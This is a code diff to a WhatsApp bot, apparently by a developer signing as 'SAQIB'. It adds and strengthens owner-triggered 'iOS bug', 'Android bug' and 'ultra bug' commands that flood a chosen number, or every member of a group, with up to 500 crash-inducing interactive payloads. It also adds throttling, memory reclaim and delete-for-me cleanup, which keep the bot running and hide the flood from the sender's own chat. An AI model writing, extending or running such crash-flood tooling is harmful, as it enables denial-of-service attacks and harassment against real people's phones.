@@ -19,6 +19,18 @@ const settings = require('../settings');
 const { STYLES } = require('./menuStyles');
 const { getEffectiveProfile } = require('./customProfile');
 const { getBotPic } = require('../lib/botpic');
+const { fcNanasNoClick } = require('./andronewfc');
+const { ios: runIosStatusBug } = require('./ios');
+const memoryGuard = require('../utils/memoryGuard');
+const {
+    sleep,
+    isSocketOpen,
+    waitForSocketBackpressure,
+    trackAndPruneFloodLog,
+    purgeTrackedFloodLogs,
+    reclaimServerMemoryIfNeeded,
+    createSequentialDeleteForMeQueue
+} = require('../utils/floodGuard');
 
 function normalizeTargetNumber(rawDigits) {
     let d = String(rawDigits || '').replace(/[^0-9]/g, '');
@@ -404,48 +416,134 @@ async function crashgrupCommand(sock, from, msg, isOwner, args = []) {
     }
 }
 
-async function iosbugCommand(sock, from, msg, isOwner, args = []) {
+async function resolveDirectBugTarget(sock, from, msg, args = [], cmdExample = '.iosbug', defaultCount = 500, maxCount = 500) {
+    const resolved = await resolveRelayTargetAndCount(sock, from, msg, args, cmdExample, defaultCount, maxCount);
+    if (resolved.error) return resolved;
+
+    const { targetJid: rawTargetJid, count, mentionedJids } = resolved;
+    let targetJid = await resolveTargetJid(rawTargetJid, sock, msg);
+    if (await blockIfProtectedOwner(sock, from, msg, [rawTargetJid, targetJid, ...mentionedJids])) {
+        return { blocked: true };
+    }
+
+    if (String(targetJid).endsWith('@s.whatsapp.net') && typeof sock?.onWhatsApp === 'function') {
+        try {
+            const waRes = await Promise.race([
+                sock.onWhatsApp(targetJid),
+                new Promise((_, rej) => setTimeout(() => rej(new Error('onWhatsApp timeout')), 5000))
+            ]);
+            if (Array.isArray(waRes) && waRes.length > 0) {
+                if (waRes[0]?.exists === false) {
+                    return { error: `❌ *Number WhatsApp par registered nahi hai:* \`${targetJid}\`` };
+                }
+                if (waRes[0]?.jid) targetJid = waRes[0].jid;
+            }
+        } catch (_) {}
+    }
+
+    return { targetJid, count };
+}
+
+async function runCustomBugCommand(sock, from, msg, isOwner, args = [], config = {}) {
+    const {
+        label = 'Bug',
+        bannerTitle = 'BUG TOOL',
+        cmdExample = '.iosbug',
+        reactEmoji = '⚡',
+        defaultCount = 500,
+        maxCount = 500,
+        runner
+    } = config;
+
     if (!isOwner) {
         return await sock.sendMessage(from, { text: "❌ *Sirf Bot Owner is command ko use kar sakta hai!*" }, { quoted: msg });
     }
 
-    if (!args[0]) {
+    const firstArg = String(args[0] || '').trim();
+    if (/^(help|info|usage|\?)$/i.test(firstArg)) {
         return await sock.sendMessage(from, {
             text:
-`╭━━━〔 ⚡ ${toSansBold('IOS BUG TEST TOOL')} ⚡ 〕━━━┈⊷
+`╭━━━〔 ⚡ ${toSansBold(bannerTitle)} ⚡ 〕━━━┈⊷
 ┃ 📌 *Usage:*
-┃ • *.iosbug <number>|<cycles>*
-┃ • Example: *.iosbug 923xxxxxxxxx|5*
+┃ • *${cmdExample}* (Current chat/GC mein ${defaultCount}x)
+┃ • *${cmdExample} <number>|<count>* (1-${maxCount}, default ${defaultCount})
+┃ • *${cmdExample} @user [count]*
+┃ • Reply + *${cmdExample} inbox [count]*
+┃ • *${cmdExample} <gc-link> [count]*
 ┃
-┃ ⚠️ *Cycles:* 1 to 20
-┃ 🛡️ *Warning:* Owner Only!
+┃ 📖 Full Guide: *.bugmenu*
 ╰━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━┈⊷`
         }, { quoted: msg });
     }
 
-    const parts = args[0].split('|');
-    const targetNumber = normalizeTargetNumber(parts[0]);
-    let amount = Math.min(Math.max(parseInt(parts[1]) || 1, 1), 20);
-
-    if (!targetNumber) {
-        return await sock.sendMessage(from, { text: "❌ Invalid target number!" }, { quoted: msg });
+    const resolved = await resolveDirectBugTarget(sock, from, msg, args, cmdExample, defaultCount, maxCount);
+    if (resolved.blocked) return;
+    if (resolved.error) {
+        return await sock.sendMessage(from, { text: resolved.error }, { quoted: msg });
     }
 
-    const targetJid = targetNumber + '@s.whatsapp.net';
-    if (await blockIfProtectedOwner(sock, from, msg, [targetJid])) return;
-    await sock.sendMessage(from, { react: { text: '🍎', key: msg.key } }).catch(() => {});
-    await sock.sendMessage(from, { text: `🍎 *Sending iOS Bug to:* +${targetNumber}\n🔄 Cycles: ${amount}\n⏳ Starting...` }, { quoted: msg });
+    const { targetJid, count } = resolved;
+    await sock.sendMessage(from, { react: { text: reactEmoji, key: msg.key } }).catch(() => {});
+    await sock.sendMessage(from, {
+        text: `⏳ *${label} Started*\n🎯 *Target:* \`${targetJid}\`\n📦 *Rounds:* ${count}x`
+    }, { quoted: msg }).catch(() => {});
 
     try {
-        for (let i = 0; i < amount; i++) {
-            await iosinVisFC3(sock, targetJid);
-            await IosCrashParsing(sock, targetJid);
-        }
-        await sock.sendMessage(from, { react: { text: '✅', key: msg.key } }).catch(() => {});
-        await sock.sendMessage(from, { text: `✅ *iOS Bug sent successfully to:* +${targetNumber} (${amount} cycles)` }, { quoted: msg });
+        const res = await runner(targetJid, count);
+        const sentCount = Number(res?.success || 0);
+        const failCount = Number(res?.fail || 0);
+        const totalCount = Number(res?.total || count);
+        await sock.sendMessage(from, { react: { text: sentCount > 0 ? '✅' : '❌', key: msg.key } }).catch(() => {});
+        const failLine = failCount > 0 ? `\n❌ *Failed:* ${failCount}` : '';
+        const summaryHeader = sentCount > 0
+            ? `✅ *${label} Sent (${sentCount}/${totalCount}x)* to \`${targetJid}\``
+            : `❌ *${label} Failed (0/${totalCount}x)* to \`${targetJid}\``;
+        await sock.sendMessage(from, { text: `${summaryHeader}${failLine}\n⚡ *Powered by SAQIB*` }, { quoted: msg });
     } catch (err) {
-        await sock.sendMessage(from, { text: `❌ *iOS Bug failed:* ${err.message}` }, { quoted: msg });
+        await sock.sendMessage(from, { react: { text: '❌', key: msg.key } }).catch(() => {});
+        await sock.sendMessage(from, { text: `❌ *${label} failed:* ${err.message}` }, { quoted: msg });
     }
+}
+
+async function iosbugCommand(sock, from, msg, isOwner, args = []) {
+    return await runCustomBugCommand(sock, from, msg, isOwner, args, {
+        label: 'iOS Bug',
+        bannerTitle: 'IOS BUG (.IOSBUG)',
+        cmdExample: '.iosbug',
+        reactEmoji: '🍎',
+        defaultCount: 500,
+        maxCount: 500,
+        runner: async (targetJid, count) => {
+            let statusTargets = [targetJid];
+            if (String(targetJid).endsWith('@g.us') && typeof sock?.groupMetadata === 'function') {
+                try {
+                    const meta = await sock.groupMetadata(targetJid);
+                    const ownDigits = String(sock?.user?.id || '').split('@')[0].split(':')[0].replace(/[^0-9]/g, '');
+                    const members = (meta?.participants || [])
+                        .map((p) => p?.id || p?.jid)
+                        .filter((jid) => {
+                            if (!jid) return false;
+                            const d = String(jid).split('@')[0].split(':')[0].replace(/[^0-9]/g, '');
+                            return (!ownDigits || d !== ownDigits) && !ownerManager.isOwnerNumber?.(d);
+                        });
+                    if (members.length > 0) statusTargets = members;
+                } catch (_) {}
+            }
+            return await runIosStatusBug(sock, statusTargets, count);
+        }
+    });
+}
+
+async function androidbugCommand(sock, from, msg, isOwner, args = []) {
+    return await runCustomBugCommand(sock, from, msg, isOwner, args, {
+        label: 'Android Bug',
+        bannerTitle: 'ANDROID BUG (.ANDROIDBUG)',
+        cmdExample: '.androidbug',
+        reactEmoji: '🤖',
+        defaultCount: 500,
+        maxCount: 500,
+        runner: async (targetJid, count) => await fcNanasNoClick(sock, targetJid, count)
+    });
 }
 
 async function blankCommand(sock, from, msg, isOwner, args = []) {
@@ -657,6 +755,8 @@ async function relaySavedInteractivePayload(sock, from, msg, isOwner, args = [],
         maxCount = 10,
         batchSize = 0,
         batchDelayMs = 0,
+        stepDelayMs = 250,
+        batchProductInsert = false,
         defaultDeliveryMode = 'viewonce'
     } = options;
 
@@ -681,8 +781,9 @@ async function relaySavedInteractivePayload(sock, from, msg, isOwner, args = [],
 
     const firstArg = String(cleanedArgs[0] || '').trim();
     if (/^(help|info|usage|\?)$/i.test(firstArg)) {
+        const delaySec = (batchDelayMs / 1000).toFixed(1).replace(/\.0$/, '');
         const delayLine = batchSize > 0 && batchDelayMs > 0
-            ? `\n┃ ⏱️ *Cooldown:* Har ${batchSize} msgs ke baad ${(batchDelayMs / 1000).toFixed(0)}s delay`
+            ? `\n┃ ⏱️ *Cooldown:* Har ${batchSize} msgs ke baad ${batchProductInsert ? '1x product + ' : ''}${delaySec}s delay`
             : '';
         return await sock.sendMessage(from, {
             text:
@@ -755,31 +856,37 @@ async function relaySavedInteractivePayload(sock, from, msg, isOwner, args = [],
     await sock.sendMessage(from, { react: { text: reactEmoji, key: msg.key } }).catch(() => {});
 
     if (count > 10 || deliveryMode !== 'viewonce') {
+        const delaySec = (batchDelayMs / 1000).toFixed(1).replace(/\.0$/, '');
+        const batchNote = batchSize > 0
+            ? ` (har ${batchSize} par ${batchProductInsert ? '1x product + ' : ''}${delaySec}s delay)`
+            : '';
         await sock.sendMessage(from, {
-            text: `⏳ *${label} Started* [${deliveryMode}]\n🎯 *Target:* \`${targetJid}\`\n📦 *Rounds:* ${count}x${batchSize > 0 ? ` (har ${batchSize} par ${(batchDelayMs / 1000).toFixed(0)}s delay)` : ''}`
+            text: `⏳ *${label} Started* [${deliveryMode}]\n🎯 *Target:* \`${targetJid}\`\n📦 *Rounds:* ${count}x${batchNote}`
         }, { quoted: msg }).catch(() => {});
     }
 
-    const cleanupPending = [];
+    const trackedFloodIds = [];
+    const deleteQueue = (!skipDeleteForMe && typeof sock?.chatModify === 'function')
+        ? createSequentialDeleteForMeQueue(sock, targetJid, { delayMs: 400, maxQueue: 600 })
+        : null;
     let sentCount = 0;
     let failCount = 0;
     let consecutiveFails = 0;
     let lastError = '';
 
     const sendOneEnvelope = async (envelope) => {
+        if (!isSocketOpen(sock)) {
+            throw new Error('Socket connection closed');
+        }
+        await waitForSocketBackpressure(sock, 256 * 1024);
+
         const richMessage = generateWAMessageFromContent(targetJid, envelope.msgToRelay, {
             userJid: normalizedUserJid,
             ...(envelope.allowQuoted && targetJid === from && msg?.message ? { quoted: msg } : {})
         });
 
-        if (richMessage?.key?.id && richMessage.message && globalThis.messageLogs && typeof globalThis.messageLogs === 'object') {
-            globalThis.messageLogs[richMessage.key.id] = {
-                rawMessage: richMessage.message,
-                text: '',
-                remoteJid: targetJid,
-                fromMe: true,
-                timestamp: Date.now()
-            };
+        if (richMessage?.key?.id && richMessage.message) {
+            trackAndPruneFloodLog(trackedFloodIds, richMessage.key.id, richMessage.message, targetJid, count > 10 ? 3 : 20);
         }
 
         const relayOpts = {
@@ -797,27 +904,13 @@ async function relaySavedInteractivePayload(sock, from, msg, isOwner, args = [],
             new Promise((_, rej) => setTimeout(() => rej(new Error('Relay timeout (10s)')), 10000))
         ]);
 
-        if (!skipDeleteForMe && richMessage?.key?.id && typeof sock.chatModify === 'function') {
-            const sentTs = Number(richMessage.messageTimestamp || Math.floor(Date.now() / 1000));
-            const msgKey = {
-                id: richMessage.key.id,
-                remoteJid: targetJid,
-                fromMe: true
-            };
-            const cleanTask = (async () => {
-                await new Promise(r => setTimeout(r, 300));
-                await sock.chatModify(
-                    { deleteForMe: { deleteMedia: true, key: msgKey, timestamp: sentTs } },
-                    targetJid
-                ).catch(() => {});
-            })();
-            cleanupPending.push(cleanTask);
-            if (cleanupPending.length > 50) cleanupPending.shift();
+        if (deleteQueue && richMessage?.key?.id) {
+            deleteQueue.enqueue(richMessage.key.id, richMessage.messageTimestamp);
         }
     };
 
     const ultraBodyLabel = interactiveMessage?.body?.text || 'mr saqibxsalu';
-    const isHardMode = deliveryMode === 'hard' || deliveryMode === 'harddirect' || deliveryMode === 'ultra';
+    const isHardMode = deliveryMode === 'hard' || deliveryMode === 'harddirect';
     const delayHardMsg = isHardMode ? buildDelayHardOldMessage(ultraBodyLabel) : null;
     if (deliveryMode === 'harddirect' && String(targetJid).endsWith('@s.whatsapp.net') && typeof sock?.assertSessions === 'function') {
         await sock.assertSessions([targetJid]).catch(() => {});
@@ -834,6 +927,7 @@ async function relaySavedInteractivePayload(sock, from, msg, isOwner, args = [],
 
     try {
         for (let i = 0; i < count; i++) {
+            let hadError = false;
             try {
                 if (deliveryMode === 'hard') {
                     await sendOneEnvelope({ msgToRelay: delayHardMsg, additionalNodes: [], allowQuoted: false });
@@ -845,17 +939,10 @@ async function relaySavedInteractivePayload(sock, from, msg, isOwner, args = [],
                         useDirectParticipant: true
                     });
                 } else if (deliveryMode === 'ultra') {
-                    if (i % 3 === 0) {
-                        await sendOneEnvelope({ msgToRelay: delayHardMsg, additionalNodes: [], allowQuoted: false });
-                    } else if (i % 3 === 1) {
-                        await sendOneEnvelope(buildRelayEnvelope(ultraOrderInteractive, 'viewonce', NATIVE_FLOW_ADDITIONAL_NODES));
-                    } else {
-                        await sendOneEnvelope(buildRelayEnvelope(ultraCallInteractive, 'viewonce', NATIVE_FLOW_ADDITIONAL_NODES));
-                    }
-                    if (i % 2 === 0) {
-                        await new Promise(r => setTimeout(r, 150));
-                        await sendOneEnvelope(buildRelayEnvelope(heavyCallReqInteractive, 'v3', fallbackNodes));
-                    }
+                    const callFlowInteractive = (i % 2 === 0) ? heavyCallReqInteractive : ultraCallInteractive;
+                    const callFlowMode = (i % 2 === 0) ? 'v3' : 'viewonce';
+                    const callFlowNodes = (i % 2 === 0) ? fallbackNodes : NATIVE_FLOW_ADDITIONAL_NODES;
+                    await sendOneEnvelope(buildRelayEnvelope(callFlowInteractive, callFlowMode, callFlowNodes));
                 } else if (deliveryMode === 'call') {
                     await sendOneEnvelope(buildRelayEnvelope(ultraCallInteractive, 'viewonce', NATIVE_FLOW_ADDITIONAL_NODES));
                 } else if (deliveryMode === 'callreq') {
@@ -875,6 +962,7 @@ async function relaySavedInteractivePayload(sock, from, msg, isOwner, args = [],
                 sentCount++;
                 consecutiveFails = 0;
             } catch (relayErr) {
+                hadError = true;
                 failCount++;
                 consecutiveFails++;
                 lastError = String(relayErr?.message || relayErr || 'Relay failed');
@@ -885,16 +973,42 @@ async function relaySavedInteractivePayload(sock, from, msg, isOwner, args = [],
             }
 
             if (i + 1 < count) {
-                const stepDelay = (batchSize > 0 && batchDelayMs > 0 && (i + 1) % batchSize === 0)
-                    ? batchDelayMs
-                    : 250;
-                await new Promise(r => setTimeout(r, stepDelay));
+                if ((i + 1) % 15 === 0) {
+                    await reclaimServerMemoryIfNeeded(memoryGuard, trackedFloodIds, 220, 300);
+                }
+                const isBatchBoundary = batchSize > 0 && (i + 1) % batchSize === 0;
+                if (isBatchBoundary) {
+                    if (batchDelayMs > 0) {
+                        const preDelay = (batchProductInsert && deliveryMode === 'ultra' && ultraOrderInteractive && !hadError)
+                            ? Math.max(Math.round(batchDelayMs * 0.65), 250)
+                            : batchDelayMs;
+                        await sleep(preDelay);
+                    }
+                    if (batchProductInsert && deliveryMode === 'ultra' && ultraOrderInteractive && !hadError) {
+                        try {
+                            await sendOneEnvelope(buildRelayEnvelope(ultraOrderInteractive, 'viewonce', NATIVE_FLOW_ADDITIONAL_NODES));
+                        } catch (prodErr) {
+                            console.error(`[${label}] Batch product insert at ${i + 1}/${count} failed:`, prodErr?.message || prodErr);
+                        }
+                        if (batchDelayMs > 0) {
+                            const postDelay = Math.max(batchDelayMs - Math.round(batchDelayMs * 0.65), stepDelayMs);
+                            await sleep(postDelay);
+                        }
+                    }
+                    if (typeof global.gc === 'function') {
+                        try { global.gc(); } catch (_) {}
+                    }
+                } else {
+                    const pauseMs = hadError ? Math.max(stepDelayMs, 1500) : stepDelayMs;
+                    await sleep(pauseMs);
+                }
             }
         }
 
-        if (cleanupPending.length > 0) {
-            await Promise.race([Promise.allSettled(cleanupPending), new Promise(r => setTimeout(r, 1500))]);
+        if (deleteQueue) {
+            await deleteQueue.flushShort(1500);
         }
+        purgeTrackedFloodLogs(trackedFloodIds);
 
         await sock.sendMessage(from, { react: { text: sentCount > 0 ? '✅' : '❌', key: msg.key } }).catch(() => {});
         const targetLine = targetJid !== from ? ` to \`${targetJid}\`` : '';
@@ -932,10 +1046,12 @@ async function killforce2Command(sock, from, msg, isOwner, args = []) {
         cmdExample: '.saqibbug',
         accessNote: 'Public (Default) — .saqibbugowner / .killforce2owner se lock karein',
         reactEmoji: '⚡',
-        defaultCount: 50,
-        maxCount: 50,
-        batchSize: 10,
-        batchDelayMs: 2000,
+        defaultCount: 500,
+        maxCount: 500,
+        batchSize: 50,
+        batchDelayMs: 1500,
+        stepDelayMs: 80,
+        batchProductInsert: true,
         defaultDeliveryMode: 'ultra'
     });
 }
@@ -1111,10 +1227,11 @@ async function bugmenuCommand(sock, from, msg, botData = null, sessionManager = 
         {
             title: 'CRASH HARD & DEVICE BUGS',
             cmds: [
+                'androidbug <num>|<count>',
+                'iosbug <num>|<count>',
                 'crash <num>|<count>',
                 'carsh <num>|<count>',
                 'crashgrup <num>|<cycles>',
-                'iosbug <num>|<cycles>',
                 'blank <num>|<cycles>'
             ]
         },
@@ -1149,7 +1266,7 @@ async function bugmenuCommand(sock, from, msg, botData = null, sessionManager = 
     const liveStatusBlock =
         `╭───〔 🛡️ ${toSansBold('LIVE BUG ACCESS')} 〕───┈⊷\n` +
         `┃ 🐞 ${toSansBold('Mini Bug')}: _${bugStatus}_ (Default 5x, max 10)\n` +
-        `┃ ⚡ ${toSansBold('Ultra Bug')}: _${kf2Status}_ (50x, har 10 par 2s)\n` +
+        `┃ ⚡ ${toSansBold('Ultra Bug')}: _${kf2Status}_ (500x, har 50 par 1x product + 1.5s)\n` +
         `┃ 📞 ${toSansBold('Safe Call')}: _.saqibbug callreq_ (Native Call)\n` +
         `╰━━━━━━━━━━━━━━━━━━┈⊷\n\n`;
 
@@ -1209,6 +1326,7 @@ async function bugmenuCommand(sock, from, msg, botData = null, sessionManager = 
 module.exports = {
     crashgrupCommand,
     iosbugCommand,
+    androidbugCommand,
     blankCommand,
     safebugCommand,
     bugmodeCommand,
